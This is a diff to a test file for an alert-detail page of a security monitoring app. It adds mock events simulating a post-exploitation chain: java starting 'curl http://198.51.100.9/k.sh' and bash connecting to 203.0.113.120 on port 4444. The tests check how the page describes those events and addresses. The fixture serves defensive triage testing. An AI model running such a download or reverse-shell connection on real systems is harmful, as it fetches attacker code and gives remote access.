@@ -301,6 +301,69 @@ describe('alert detail', () => {
     expect(alert).toMatchObject({ status: 'closed', resolution: 'true_positive' });
   });
 
+  it('says what its events did, and where an address of others is in them (S54)', async () => {
+    const db = mockDb();
+    const alert = alertByTitle('SQL Injection Strings In URI');
+    const [id] = db.alertEvents.get(alert.id) ?? [];
+    const template = db.events.find((event) => event.id === id);
+    if (!template) throw new Error('no event');
+    const connection = {
+      ...template,
+      id: '019a1b2c-3d4e-7f00-8a00-0000000001e1',
+      source: 'sysmon' as const,
+      category: 'network' as const,
+      action: 'network_connection',
+      outcome: 'success' as const,
+      user: 'inventario',
+      srcIp: '10.20.0.50',
+      message: '{}',
+      fields: {
+        'process.name': 'bash',
+        'destination.ip': '203.0.113.120',
+        'destination.port': 4444,
+      },
+    };
+    const download = {
+      ...connection,
+      id: '019a1b2c-3d4e-7f00-8a00-0000000001e2',
+      category: 'process' as const,
+      action: 'process_start',
+      fields: {
+        'process.name': 'curl',
+        'process.parent.name': 'java',
+        CommandLine: 'curl http://198.51.100.9/k.sh',
+      },
+    };
+    db.events.push(download, connection);
+    db.alertEvents.set(alert.id, [download.id, connection.id]);
+    alert.entities = {
+      ips: ['203.0.113.120', '198.51.100.9', '10.20.0.50'],
+      users: ['inventario'],
+      hosts: [],
+    };
+    renderApp({ path: `/alerts/${alert.id}`, language: 'en' });
+    const happened = within(
+      (await screen.findByRole('heading', { name: 'What happened' })).closest(
+        'section',
+      ) as HTMLElement,
+    );
+    expect(
+      happened.getByText(
+        'java started curl as inventario. bash connected to 203.0.113.120, port 4444, as inventario.',
+      ),
+    ).toBeInTheDocument();
+    const line = (name: string) => happened.getByRole('link', { name }).closest('li');
+    expect(line('203.0.113.120')).toHaveTextContent('the host connected to it, port 4444');
+    expect(line('198.51.100.9')).toHaveTextContent('it is in a command');
+    expect(line('10.20.0.50')).not.toHaveTextContent(/connected|command/);
+  });
+
+  it('offers to look for an address in the events when no alert names it (S54)', async () => {
+    renderApp({ path: '/alerts?ip=203.0.113.250', language: 'en' });
+    const link = await screen.findByRole('link', { name: 'Look for 203.0.113.250 in the events' });
+    expect(link).toHaveAttribute('href', '/events?q=203.0.113.250&range=7d');
+  });
+
   it('shows the DRL 1.1 attribution of a SigmaHQ rule: author, rule link and license', async () => {
     const alert = alertByTitle('SQL Injection Strings In URI');
     renderApp({ path: `/alerts/${alert.id}`, language: 'en' });
@@ -377,7 +440,7 @@ describe('alert detail', () => {
   it('reads from what happened to the rule, with the controls after the evidence', async () => {
     const alert = alertByTitle('SQL Injection Strings In URI');
     renderApp({ path: `/alerts/${alert.id}`, language: 'en' });
-    await screen.findByRole('heading', { name: 'Triage steps' });
+    await screen.findByRole('heading', { name: 'To find out what happened' });
     // The order of the page is the order on a phone and for a screen reader; from 1280 px
     // the controls and the host are drawn beside the rest (S50b-05).
     const page = within(screen.getByRole('main'));
